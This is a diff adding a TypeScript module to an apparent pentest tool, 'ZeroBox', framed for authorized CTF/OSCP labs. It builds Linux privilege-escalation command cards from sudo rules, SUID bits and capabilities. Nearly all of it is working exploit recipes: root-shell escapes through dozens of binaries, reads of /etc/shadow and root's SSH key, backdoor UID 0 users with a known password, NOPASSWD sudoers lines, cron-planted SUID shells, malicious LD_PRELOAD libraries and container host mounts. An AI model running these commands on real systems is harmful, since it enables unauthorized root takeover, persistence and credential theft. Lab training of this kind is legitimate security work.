@@ -1,0 +1,432 @@
+/**
+ * "Escalate (lab)" next steps for PrivEsc findings.
+ *
+ * Original ZeroBox guidance, written for authorized CTF / OSCP-style lab machines.
+ * Built from archetype x context templates plus a small set of per-binary overrides.
+ * The exact full path and the exact sudo rule arguments from the finding are always used.
+ */
+
+import { quotePosixPath } from '../utils/privescDetect';
+import type {
+  BinaryArchetype,
+  BinaryAuditProfile,
+  BinaryCommandAudit,
+  BinaryContext,
+} from './privescBinaries';
+
+export type EscalationCard = BinaryCommandAudit & { kind: 'escalate' };
+
+export interface EscalationOptions {
+  /** Arguments fixed by the sudo rule, e.g. `/var/log/app/*.log`. */
+  sudoArgs?: string;
+  /** True when the sudo rule carries NOPASSWD. Undefined = unknown (reference view). */
+  hasNoPasswd?: boolean;
+  /** Run-as user from the sudo rule, e.g. `root` or `(root)` or `user2`. */
+  runAs?: string;
+  /** Capability string from getcap, e.g. `cap_setuid+ep`. */
+  capability?: string;
+  /** File to read or write in file-read / file-write steps. */
+  targetFile?: string;
+}
+
+export type SpecialEscalationKind =
+  | 'docker-group'
+  | 'lxd-group'
+  | 'disk-group'
+  | 'writable-passwd'
+  | 'writable-shadow'
+  | 'writable-sudoers'
+  | 'writable-cron'
+  | 'ld-preload'
+  | 'ld-library-path'
+  | 'sudo-all'
+  | 'nfs-no-root-squash';
+
+const ANCHOR: Record<BinaryContext, string> = {
+  sudo: 'sudo',
+  suid: 'suid',
+  cap: 'capabilities',
+  'file-read': 'file-read',
+  'file-write': 'file-write',
+  shell: 'shell',
+  'lib-load': 'library-load',
+};
+
+/** External reference link for a binary, anchored at the relevant context. Never fetched. */
+export function binaryReferenceUrl(name: string, context?: BinaryContext): string {
+  const base = `https://gtfobins.github.io/gtfobins/${encodeURIComponent(name)}/`;
+  return context ? `${base}#${ANCHOR[context]}` : base;
+}
+
+/** Recipe: given the invocation prefix (e.g. `sudo /usr/bin/find` or `/usr/bin/find`), return the command. */
+type Recipe = {
+  cmd: (p: string, t: string) => string;
+  how: string;
+};
+
+type ContextRecipes = Partial<Record<'sudo' | 'suid' | 'cap' | 'file-read' | 'file-write', Recipe>>;
+
+// --- Per-family recipes -------------------------------------------------------
+
+const PY: ContextRecipes = {
+  sudo: { cmd: (p) => `${p} -c 'import os; os.system("/bin/sh")'`, how: 'Python runs a shell as the sudo target user.' },
+  suid: { cmd: (p) => `${p} -c 'import os; os.execl("/bin/sh", "sh", "-p")'`, how: 'execl keeps the effective UID; `-p` stops sh from dropping it.' },
+  cap: { cmd: (p) => `${p} -c 'import os; os.setuid(0); os.system("/bin/sh")'`, how: 'cap_setuid lets Python switch its real UID to 0 before starting a shell.' },
+  'file-read': { cmd: (p, t) => `${p} -c 'print(open("${t}").read())'`, how: 'Reads the file with the elevated privileges.' },
+};
+
+const RECIPES: Record<string, ContextRecipes> = {
+  python: PY,
+  python2: PY,
+  python3: PY,
+  perl: {
+    sudo: { cmd: (p) => `${p} -e 'exec "/bin/sh";'`, how: 'Perl replaces itself with a shell.' },
+    suid: { cmd: (p) => `${p} -e 'exec "/bin/sh", "-p";'`, how: '`-p` keeps the elevated effective UID.' },
+    cap: { cmd: (p) => `${p} -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/sh";'`, how: 'cap_setuid lets Perl call setuid(0) before starting the shell.' },
+  },
+  ruby: {
+    sudo: { cmd: (p) => `${p} -e 'exec "/bin/sh"'`, how: 'Ruby replaces itself with a shell.' },
+    suid: { cmd: (p) => `${p} -e 'exec "/bin/sh", "-p"'`, how: '`-p` keeps the elevated effective UID.' },
+    cap: { cmd: (p) => `${p} -e 'Process::Sys.setuid(0); exec "/bin/sh"'`, how: 'cap_setuid lets Ruby switch to UID 0 first.' },
+  },
+  php: {
+    sudo: { cmd: (p) => `${p} -r 'system("/bin/sh");'`, how: 'PHP runs a shell as the sudo target user.' },
+    suid: { cmd: (p) => `${p} -r 'pcntl_exec("/bin/sh", ["-p"]);'`, how: 'Needs the pcntl extension; `-p` keeps the elevated UID.' },
+    cap: { cmd: (p) => `${p} -r 'posix_setuid(0); system("/bin/sh");'`, how: 'cap_setuid lets PHP switch to UID 0 first (posix extension).' },
+  },
+  node: {
+    sudo: { cmd: (p) => `${p} -e 'require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})'`, how: 'Node spawns an interactive shell.' },
+    suid: { cmd: (p) => `${p} -e 'require("child_process").spawn("/bin/sh", ["-p"], {stdio: [0, 1, 2]})'`, how: '`-p` keeps the elevated effective UID.' },
+    cap: { cmd: (p) => `${p} -e 'process.setuid(0); require("child_process").spawn("/bin/sh", {stdio: [0, 1, 2]})'`, how: 'cap_setuid lets Node switch to UID 0 first.' },
+  },
+  lua: {
+    sudo: { cmd: (p) => `${p} -e 'os.execute("/bin/sh")'`, how: 'Lua runs a shell.' },
+    'file-read': { cmd: (p, t) => `${p} -e 'local f=io.open("${t}"); print(f:read("a"))'`, how: 'Reads the file with the elevated privileges.' },
+  },
+  awk: {
+    sudo: { cmd: (p) => `${p} 'BEGIN {system("/bin/sh")}'`, how: 'awk runs a shell from its BEGIN block.' },
+    suid: { cmd: (p, t) => `${p} '//' ${t}`, how: 'system() goes through sh, which drops SUID, so use awk to read files instead.' },
+    'file-read': { cmd: (p, t) => `${p} '//' ${t}`, how: 'Prints every line of the file.' },
+  },
+  find: {
+    sudo: { cmd: (p) => `${p} . -exec /bin/sh \\; -quit`, how: 'find runs the shell as its -exec action.' },
+    suid: { cmd: (p) => `${p} . -exec /bin/sh -p \\; -quit`, how: '`-p` keeps the elevated effective UID.' },
+  },
+  env: {
+    sudo: { cmd: (p) => `${p} /bin/sh`, how: 'env just runs the program it is given.' },
+    suid: { cmd: (p) => `${p} /bin/sh -p`, how: '`-p` keeps the elevated effective UID.' },
+  },
+  vim: {
+    sudo: { cmd: (p) => `${p} -c ':!/bin/sh'`, how: 'vim runs a shell command from its command line. If `:!` is blocked, try `-c \':py3 import os; os.execl("/bin/sh", "sh")\'` (needs +python3 in `vim --version`).' },
+    suid: { cmd: (p) => `${p} -c ':py3 import os; os.execl("/bin/sh", "sh", "-pc", "reset; exec sh -p")'`, how: 'Needs +python3 in `vim --version`; `-p` keeps the elevated UID.' },
+    cap: { cmd: (p) => `${p} -c ':py3 import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'`, how: 'Needs +python3; cap_setuid lets vim\'s Python switch to UID 0.' },
+  },
+  less: {
+    sudo: { cmd: (p) => `${p} /etc/profile`, how: 'Inside less, type `!/bin/sh` and press Enter.' },
+    suid: { cmd: (p, t) => `${p} ${t}`, how: 'SUID less reads protected files. Its `!` shell escape drops privileges.' },
+  },
+  more: {
+    sudo: { cmd: (p) => `TERM= ${p} /etc/profile`, how: 'Make the terminal small so more pauses, then type `!/bin/sh`.' },
+    suid: { cmd: (p, t) => `${p} ${t}`, how: 'SUID more reads protected files.' },
+  },
+  man: {
+    sudo: { cmd: (p) => `${p} man`, how: 'man opens a pager: type `!/bin/sh` and press Enter.' },
+  },
+  git: {
+    sudo: { cmd: (p) => `${p} -p help config`, how: 'git opens its pager: type `!/bin/sh` and press Enter.' },
+  },
+  journalctl: {
+    sudo: { cmd: (p) => p, how: 'Make the terminal small so the pager opens, then type `!/bin/sh`.' },
+  },
+  systemctl: {
+    sudo: { cmd: (p) => `${p} status`, how: 'Make the terminal small so the pager opens, then type `!/bin/sh`. A writable unit file is another route.' },
+  },
+  tar: {
+    sudo: { cmd: (p) => `${p} -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh`, how: 'tar runs the checkpoint action as a command.' },
+    cap: { cmd: (p, t) => `${p} -cf /tmp/zb.tar ${t} && tar -xOf /tmp/zb.tar`, how: 'With cap_dac_read_search, tar archives files you cannot read; extract to stdout.' },
+    'file-read': { cmd: (p, t) => `${p} -cf /tmp/zb.tar ${t} && tar -xOf /tmp/zb.tar`, how: 'Archives the protected file, then prints it.' },
+  },
+  zip: {
+    sudo: { cmd: (p) => `TF=$(mktemp -u); ${p} $TF /etc/hosts -T -TT 'sh #'; rm -f $TF`, how: 'zip runs the -TT test command through a shell.' },
+  },
+  rsync: {
+    sudo: { cmd: (p) => `${p} -e 'sh -c "sh 0<&2 1>&2"' 127.0.0.1:/dev/null`, how: 'rsync runs its remote shell option locally.' },
+  },
+  nmap: {
+    sudo: { cmd: (p) => `TF=$(mktemp); echo 'os.execute("/bin/sh")' > $TF; ${p} --script=$TF`, how: 'Runs a Lua script as root (nmap 5.x+). On nmap 2.02-5.21 use `--interactive` then `!sh`. Check `nmap --version` first.' },
+  },
+  gdb: {
+    sudo: { cmd: (p) => `${p} -nx -ex '!sh' -ex quit`, how: 'gdb runs a shell command.' },
+    suid: { cmd: (p) => `${p} -nx -ex 'python import os; os.execl("/bin/sh", "sh", "-p")' -ex quit`, how: 'Needs Python support in gdb; `-p` keeps the elevated UID.' },
+    cap: { cmd: (p) => `${p} -nx -ex 'python import os; os.setuid(0)' -ex '!sh' -ex quit`, how: 'cap_setuid lets gdb\'s Python switch to UID 0 first.' },
+  },
+  docker: {
+    sudo: { cmd: (p) => `${p} run -v /:/mnt --rm -it alpine chroot /mnt sh`, how: 'Mounts the host root filesystem in a container. Use any image from `docker images` instead of alpine.' },
+  },
+  mysql: {
+    sudo: { cmd: (p) => `${p} -e '\\! /bin/sh'`, how: 'The mysql client runs a shell command.' },
+  },
+  sqlite3: {
+    sudo: { cmd: (p) => `${p} /dev/null '.shell /bin/sh'`, how: 'sqlite3 runs a shell command.' },
+  },
+  apt: {
+    sudo: { cmd: (p) => `${p} changelog apt`, how: 'Opens a pager: type `!/bin/sh` and press Enter.' },
+  },
+  'apt-get': {
+    sudo: { cmd: (p) => `${p} changelog apt`, how: 'Opens a pager: type `!/bin/sh` and press Enter.' },
+  },
+  pip: {
+    sudo: {
+      cmd: (p) => `TF=$(mktemp -d); echo "import os; os.execl('/bin/sh', 'sh', '-c', 'sh <$(tty) >$(tty) 2>$(tty)')" > $TF/setup.py; ${p} install $TF`,
+      how: 'pip runs setup.py as root during install.',
+    },
+  },
+  gcc: {
+    sudo: { cmd: (p) => `${p} -wrapper /bin/sh,-s .`, how: 'gcc runs the wrapper program instead of its compiler stages.' },
+  },
+  make: {
+    sudo: { cmd: (p) => `${p} -s --eval=$'x:\\n\\t-/bin/sh'`, how: 'make runs the injected recipe as a shell command.' },
+  },
+  strace: {
+    sudo: { cmd: (p) => `${p} -o /dev/null /bin/sh`, how: 'strace starts the shell it traces.' },
+    suid: { cmd: (p) => `${p} -o /dev/null /bin/sh -p`, how: '`-p` keeps the elevated effective UID.' },
+  },
+  nano: {
+    sudo: { cmd: (p) => p, how: 'Inside nano press Ctrl+R then Ctrl+X, type `reset; sh 1>&0 2>&0` and press Enter.' },
+  },
+  ed: {
+    sudo: { cmd: (p) => p, how: 'Inside ed, type `!/bin/sh` and press Enter.' },
+  },
+  emacs: {
+    sudo: { cmd: (p) => `${p} -Q -nw --eval '(term "/bin/sh")'`, how: 'emacs opens a terminal running a shell.' },
+  },
+  cp: {
+    sudo: { cmd: (p) => passwdAppendVia(`${p} /tmp/zb.passwd /etc/passwd`), how: 'Copies a passwd file with an extra UID 0 user over the real one.' },
+    suid: { cmd: (p) => passwdAppendVia(`${p} /tmp/zb.passwd /etc/passwd`), how: 'Copies a passwd file with an extra UID 0 user over the real one.' },
+  },
+  tee: {
+    sudo: { cmd: (p) => `echo "zb:$(openssl passwd -1 -salt zb zerobox):0:0:root:/root:/bin/bash" | ${p} -a /etc/passwd && su zb`, how: 'Appends a UID 0 user (password `zerobox`) to /etc/passwd.' },
+    suid: { cmd: (p) => `echo "zb:$(openssl passwd -1 -salt zb zerobox):0:0:root:/root:/bin/bash" | ${p} -a /etc/passwd && su zb`, how: 'Appends a UID 0 user (password `zerobox`) to /etc/passwd.' },
+  },
+  base64: {
+    'file-read': { cmd: (p, t) => `${p} ${t} | base64 -d`, how: 'Encodes the protected file with privileges, decodes it as you.' },
+  },
+  xxd: {
+    'file-read': { cmd: (p, t) => `${p} ${t} | xxd -r`, how: 'Dumps the protected file with privileges, reverses it as you.' },
+  },
+  dd: {
+    'file-read': { cmd: (p, t) => `${p} if=${t}`, how: 'Copies the protected file to stdout.' },
+  },
+};
+
+// Aliases that share a family recipe.
+const ALIASES: Record<string, string> = {
+  gawk: 'awk', mawk: 'awk', nawk: 'awk',
+  vi: 'vim', nvim: 'vim', vimdiff: 'vim', rvim: 'vim', view: 'vim', rview: 'vim',
+  sqlite: 'sqlite3', mariadb: 'mysql', pip3: 'pip',
+  nodejs: 'node', 'g++': 'gcc', cc: 'gcc',
+};
+
+function passwdAppendVia(copyCmd: string): string {
+  return `cat /etc/passwd > /tmp/zb.passwd; echo "zb:$(openssl passwd -1 -salt zb zerobox):0:0:root:/root:/bin/bash" >> /tmp/zb.passwd; ${copyCmd} && su zb`;
+}
+
+// --- Archetype fallbacks ------------------------------------------------------
+
+const SHELL_ARCHETYPE: ContextRecipes = {
+  sudo: { cmd: (p) => p, how: 'The shell starts as the sudo target user.' },
+  suid: { cmd: (p) => `${p} -p`, how: '`-p` stops the shell from dropping the elevated effective UID.' },
+};
+
+const EXEC_WRAPPER_ARCHETYPE: ContextRecipes = {
+  sudo: { cmd: (p) => `${p} /bin/sh`, how: 'The wrapper runs the program it is given. Some need extra arguments first (check `--help`).' },
+  suid: { cmd: (p) => `${p} /bin/sh -p`, how: '`-p` keeps the elevated effective UID.' },
+};
+
+const PAGER_ARCHETYPE: ContextRecipes = {
+  sudo: { cmd: (p) => `${p} /etc/profile`, how: 'Inside the pager, type `!/bin/sh` and press Enter.' },
+  suid: { cmd: (p, t) => `${p} ${t}`, how: 'Read protected files. Pager shell escapes usually drop SUID privileges.' },
+};
+
+const FILE_READER_ARCHETYPE: ContextRecipes = {
+  sudo: { cmd: (p, t) => `${p} ${t}`, how: 'Reads the protected file as the sudo target user.' },
+  suid: { cmd: (p, t) => `${p} ${t}`, how: 'Reads the protected file with the SUID owner\'s privileges.' },
+  cap: { cmd: (p, t) => `${p} ${t}`, how: 'cap_dac_read_search / cap_dac_override bypass file read checks.' },
+  'file-read': { cmd: (p, t) => `${p} ${t}`, how: 'Reads the protected file with elevated privileges.' },
+};
+
+const ARCHETYPE_RECIPES: Partial<Record<BinaryArchetype, ContextRecipes>> = {
+  shell: SHELL_ARCHETYPE,
+  'exec-wrapper': EXEC_WRAPPER_ARCHETYPE,
+  pager: PAGER_ARCHETYPE,
+  'file-reader': FILE_READER_ARCHETYPE,
+};
+
+// --- Builders -----------------------------------------------------------------
+
+function sudoPrefix(runAs: string | undefined): string {
+  const user = (runAs ?? '').replace(/[()]/g, '').split(':')[0].trim();
+  if (!user || user.toLowerCase() === 'root' || user.toUpperCase() === 'ALL') return 'sudo';
+  return `sudo -u ${user}`;
+}
+
+function fillWildcards(args: string): string {
+  return args.replace(/\*/g, 'x');
+}
+
+function card(context: BinaryContext, label: string, command: string, howItWorks: string, fullPathWhy: string, needsPathWarning: boolean): EscalationCard {
+  return { kind: 'escalate', context, label, command, howItWorks, fullPathWhy, needsPathWarning };
+}
+
+function findRecipe(profile: BinaryAuditProfile | null, name: string, ctx: keyof ContextRecipes): Recipe | undefined {
+  const family = ALIASES[name] ?? name;
+  const own = RECIPES[family]?.[ctx];
+  if (own) return own;
+  const arch = profile?.archetype;
+  return arch ? ARCHETYPE_RECIPES[arch]?.[ctx] : undefined;
+}
+
+const IN_PROGRAM_ESCAPE: Record<string, string> = {
+  vim: 'Inside vim type `:set shell=/bin/sh` then `:shell`.',
+  less: 'Inside less type `!/bin/sh`.',
+  more: 'Inside more type `!/bin/sh` (shrink the terminal so it pauses).',
+  man: 'Inside the pager type `!/bin/sh`.',
+  nano: 'Inside nano press Ctrl+R then Ctrl+X, type `reset; sh 1>&0 2>&0`.',
+  ed: 'Inside ed type `!/bin/sh`.',
+  emacs: 'Inside emacs press Alt+X, type `term`, press Enter twice.',
+};
+
+function fixedArgsSudoCards(name: string, profile: BinaryAuditProfile | null, quoted: string, prefix: string, args: string, needsWarning: boolean, fullPath: string): EscalationCard[] {
+  const family = ALIASES[name] ?? name;
+  const filled = fillWildcards(args);
+  const allowed = `${prefix} ${quoted} ${filled}`;
+  const escape = IN_PROGRAM_ESCAPE[family] ?? (profile?.archetype === 'pager' ? IN_PROGRAM_ESCAPE.less : undefined);
+  const out: EscalationCard[] = [];
+  if (escape) {
+    out.push(card('sudo', `Open the allowed file, then escape to a shell`, allowed,
+      `The rule only allows \`${quoted} ${args}\`, so extra flags like \`-c\` are refused. Run the allowed command line exactly, then: ${escape}`,
+      `sudo matches the full path ${fullPath} and the argument pattern \`${args}\` exactly.`, needsWarning));
+  } else {
+    out.push(card('sudo', 'Run the exact allowed command line', allowed,
+      `The rule fixes the arguments to \`${args}\`. Look for what the program does with them (a file it reads, writes or executes) and whether you control that file.`,
+      `sudo matches the full path ${fullPath} and the argument pattern \`${args}\` exactly.`, needsWarning));
+  }
+  if (args.includes('*')) {
+    const recipe = findRecipe(profile, name, 'sudo');
+    if (recipe) {
+      const injected = recipe.cmd(`${prefix} ${quoted} ${filled}`, '/etc/shadow');
+      out.push(card('sudo', 'Wildcard: append the escape flags', injected,
+        `A \`*\` in a sudoers rule also matches spaces, so extra arguments after the allowed file often still match. ${recipe.how}`,
+        `Keep the allowed prefix \`${quoted} ${filled}\` exactly as the rule writes it.`, needsWarning));
+    }
+  }
+  return out;
+}
+
+/**
+ * Escalation steps for one binary finding in one context. Always returns at least one card:
+ * when no built-in step exists it returns a reference card pointing at the binary's page.
+ */
+export function buildEscalationSteps(
+  profile: BinaryAuditProfile | null,
+  fullPath: string,
+  context: BinaryContext,
+  opts: EscalationOptions = {}
+): EscalationCard[] {
+  const { quoted, needsWarning } = quotePosixPath(fullPath);
+  const name = profile?.name ?? fullPath.split('/').pop()?.toLowerCase() ?? fullPath;
+  const target = quotePosixPath(opts.targetFile?.trim() || '/etc/shadow').quoted;
+  const out: EscalationCard[] = [];
+  const pathWhy = `Use the exact path ${fullPath}: a different copy earlier in $PATH would not carry the privilege.`;
+
+  if (context === 'sudo') {
+    const prefix = sudoPrefix(opts.runAs);
+    const args = opts.sudoArgs?.trim();
+    if (args) {
+      out.push(...fixedArgsSudoCards(name, profile, quoted, prefix, args, needsWarning, fullPath));
+    } else {
+      const recipe = findRecipe(profile, name, 'sudo');
+      if (recipe) {
+        out.push(card('sudo', `Get a shell via sudo ${name}`, recipe.cmd(`${prefix} ${quoted}`, target), recipe.how,
+          `sudo only allows the exact path ${fullPath}; bare \`${name}\` may not match the rule.`, needsWarning));
+      }
+    }
+    if (out.length > 0 && opts.hasNoPasswd === false) {
+      out[0] = { ...out[0], howItWorks: `${out[0].howItWorks} This rule has no NOPASSWD, so sudo asks for your user's password.` };
+    }
+  } else if (context === 'suid') {
+    const recipe = findRecipe(profile, name, 'suid');
+    if (recipe) out.push(card('suid', `Use the SUID bit on ${name}`, recipe.cmd(quoted, target), recipe.how, pathWhy, needsWarning));
+  } else if (context === 'cap') {
+    const cap = (opts.capability ?? '').toLowerCase();
+    if (cap.includes('cap_dac_read_search') || cap.includes('cap_dac_override')) {
+      const reader = findRecipe(profile, name, 'file-read') ?? findRecipe(profile, name, 'cap');
+      const cmd = reader ? reader.cmd(quoted, target) : `${quoted} ${target}`;
+      out.push(card('cap', `Read protected files with ${name}`, cmd,
+        `${opts.capability} bypasses file read checks. ${reader?.how ?? `Use ${name} to read the file.`}`, pathWhy, needsWarning));
+    } else {
+      const recipe = findRecipe(profile, name, 'cap');
+      if (recipe) out.push(card('cap', `Switch to UID 0 with ${name}`, recipe.cmd(quoted, target), recipe.how, pathWhy, needsWarning));
+    }
+  } else if (context === 'file-read' || context === 'file-write') {
+    const recipe = findRecipe(profile, name, context);
+    if (recipe) out.push(card(context, context === 'file-read' ? `Read ${target} with ${name}` : `Write with ${name}`, recipe.cmd(quoted, target), recipe.how, pathWhy, needsWarning));
+  }
+
+  if (out.length === 0) {
+    const url = binaryReferenceUrl(name, context);
+    out.push(card(context, `Look up ${name} (${context})`, url,
+      `ZeroBox has no built-in step for ${name} in this context yet. Open the reference page and use the exact path ${fullPath}.`,
+      pathWhy, needsWarning));
+  }
+  return out;
+}
+
+/** Escalation steps for findings that are not tied to one binary. */
+export function buildSpecialEscalation(kind: SpecialEscalationKind, extra: { filePath?: string; allowedCommand?: string } = {}): EscalationCard[] {
+  const allowed = extra.allowedCommand?.trim() || '<allowed command from sudo -l>';
+  switch (kind) {
+    case 'docker-group':
+      return [card('shell', 'Mount the host filesystem from a container', 'docker images && docker run -v /:/mnt --rm -it alpine chroot /mnt sh',
+        'docker group members control the daemon. Replace alpine with any image listed by `docker images`.', 'The container sees the host root at /mnt.', false)];
+    case 'lxd-group':
+      return [card('shell', 'Privileged LXD container with the host mounted',
+        'lxc image list && lxc init <image> zb -c security.privileged=true && lxc config device add zb host disk source=/ path=/mnt/root recursive=true && lxc start zb && lxc exec zb /bin/sh',
+        'Needs an image: import a small Alpine image you transfer to the box if `lxc image list` is empty. The host is at /mnt/root.', 'source=/ mounts the whole host filesystem.', false)];
+    case 'disk-group':
+      return [card('shell', 'Read the raw disk with debugfs', 'df -h / && debugfs /dev/sda1',
+        'Use the device `df -h /` shows. Inside debugfs, `cat /etc/shadow` or `cat /root/.ssh/id_rsa`.', 'The disk group can read the block device directly.', false)];
+    case 'writable-passwd':
+      return [card('file-write', 'Add a UID 0 user to /etc/passwd',
+        'echo "zb:$(openssl passwd -1 -salt zb zerobox):0:0:root:/root:/bin/bash" >> /etc/passwd && su zb',
+        'Creates user `zb` with UID 0 and password `zerobox`.', 'Edit the live /etc/passwd, not a backup copy.', false)];
+    case 'writable-shadow':
+      return [card('file-write', 'Replace root\'s password hash', 'openssl passwd -6 zerobox',
+        'Copy the hash into root\'s line in /etc/shadow (second field), save, then `su root` with password `zerobox`.', 'Back up the original line first.', false)];
+    case 'writable-sudoers':
+      return [card('file-write', 'Grant yourself full sudo', 'echo "$(whoami) ALL=(ALL) NOPASSWD: ALL" >> /etc/sudoers && sudo -i',
+        'Adds a full NOPASSWD rule for your user.', 'A syntax error in sudoers breaks sudo: append one clean line.', false)];
+    case 'writable-cron': {
+      const file = extra.filePath ? quotePosixPath(extra.filePath).quoted : '<writable root script>';
+      return [card('file-write', 'Make root\'s job drop a SUID shell',
+        `echo 'cp /bin/bash /tmp/zbbash; chmod +s /tmp/zbbash' >> ${file}`,
+        'Wait for the job to run (check the schedule), then run `/tmp/zbbash -p`.', 'Append to the exact file the root job executes.', false)];
+    }
+    case 'ld-preload':
+      return [card('shell', 'Preload a library into an allowed sudo command',
+        `printf '#include <stdlib.h>\\n#include <unistd.h>\\nvoid _init(){unsetenv("LD_PRELOAD");setgid(0);setuid(0);system("/bin/sh");}\\n' > /tmp/zb.c && gcc -fPIC -shared -nostartfiles -o /tmp/zb.so /tmp/zb.c && sudo LD_PRELOAD=/tmp/zb.so ${allowed}`,
+        'env_keep keeps LD_PRELOAD, so the library runs as root before the allowed command. Needs gcc (or compile on your machine and transfer).', 'Use any command sudo -l allows.', false)];
+    case 'ld-library-path':
+      return [card('shell', 'Hijack a library of an allowed sudo command',
+        `ldd ${allowed.split(' ')[0]} && printf '#include <stdlib.h>\\n#include <unistd.h>\\nstatic void h() __attribute__((constructor));\\nvoid h(){unsetenv("LD_LIBRARY_PATH");setresuid(0,0,0);system("/bin/sh -p");}\\n' > /tmp/zb.c && gcc -fPIC -shared -o /tmp/<libname.so.N> /tmp/zb.c && sudo LD_LIBRARY_PATH=/tmp ${allowed}`,
+        'Pick a library name from the ldd output, build the file under that name in /tmp, then run the allowed command.', 'Use any command sudo -l allows.', false)];
+    case 'sudo-all':
+      return [card('sudo', 'Become root', 'sudo -i', 'The rule allows every command, so open a root shell directly.', 'sudo -i starts a root login shell.', false)];
+    case 'nfs-no-root-squash':
+      return [card('file-write', 'Plant a SUID shell through the NFS share',
+        'showmount -e <target>  # on your machine, as root: mount -o rw <target>:<export> /mnt/zb && cp /bin/bash /mnt/zb/zbbash && chmod +s /mnt/zb/zbbash',
+        'Then on the target run `<export path>/zbbash -p`. Copy a bash that matches the target\'s libc if it fails.', 'no_root_squash keeps your root UID on files you write to the share.', false)];
+    default:
+      return [];
+  }
+}
